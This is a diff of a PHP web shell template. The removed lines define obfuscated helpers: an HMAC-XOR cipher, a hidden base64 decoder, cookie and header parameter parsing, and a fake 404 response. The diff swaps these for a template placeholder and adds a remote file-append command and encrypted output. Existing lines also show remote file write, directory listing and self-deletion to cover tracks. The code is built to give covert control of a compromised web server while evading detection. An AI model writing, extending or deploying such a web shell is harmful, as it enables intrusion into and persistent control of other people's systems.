@@ -12,50 +12,7 @@
  */
 $__k = ['%K1%', '%K2%', '%K3%', '%K4%'];
 
-function __k(array $p): string {
-    return hex2bin(implode('', $p));
-}
-
-function __x(string $d, string $n, string $k): string {
-    $o = '';
-    $i = 0;
-    while (strlen($o) < strlen($d)) {
-        $o .= hash_hmac('sha256', $n . pack('N', $i), $k, true);
-        $i++;
-    }
-    return $d ^ substr($o, 0, strlen($d));
-}
-
-function __z(string $s): string {
-    $f = 'base64_decode';
-    return (string) $f($s);
-}
-
-function __in(): array {
-    $raw = function_exists('getallheaders') ? getallheaders() : [];
-    $h = [];
-    foreach ($raw as $k => $v) {
-        $h[strtolower((string) $k)] = (string) $v;
-    }
-    $p = '';
-    $q = '';
-    foreach (explode(';', $h['cookie'] ?? '') as $part) {
-        $kv = array_pad(explode('=', trim($part), 2), 2, '');
-        if ($kv[0] === '_p') {
-            $p = $kv[1];
-        }
-        if ($kv[0] === '_q') {
-            $q = $kv[1];
-        }
-    }
-    return [$p !== '' ? $p : ($h['x-p'] ?? ''), $q !== '' ? $q : ($h['x-q'] ?? '')];
-}
-
-function __404(): void {
-    header('HTTP/1.1 404 Not Found');
-    echo 'Not Found';
-    exit;
-}
+%COMMON%
 
 function __f(bool $b = false) {
     return $b;
@@ -230,6 +187,9 @@ switch ($__o) {
     case 'w':
         $__out = @file_put_contents($__c, __z((string) ($__j['d'] ?? ''))) === false ? '[write-fail]' : '[ok]';
         break;
+    case 'a':
+        $__out = @file_put_contents($__c, __z((string) ($__j['d'] ?? '')), FILE_APPEND) === false ? '[append-fail]' : '[ok]';
+        break;
     case 'l':
         $__out = @implode("\n", @scandir($__c !== '' ? $__c : '.') ?: []);
         break;
@@ -309,6 +269,10 @@ switch ($__o) {
         __404();
 }
 
+if (__f((bool) ($__j['x'] ?? false))) {
+    $__rn = substr($__nonce, 0, 7) . chr(ord($__nonce[7]) ^ 0xff);
+    $__out = base64_encode($__rn . __x($__out, $__rn, $__key));
+}
 if (__f((bool) ($__j['q'] ?? false))) {
     register_shutdown_function(function () {
         @unlink(__FILE__);
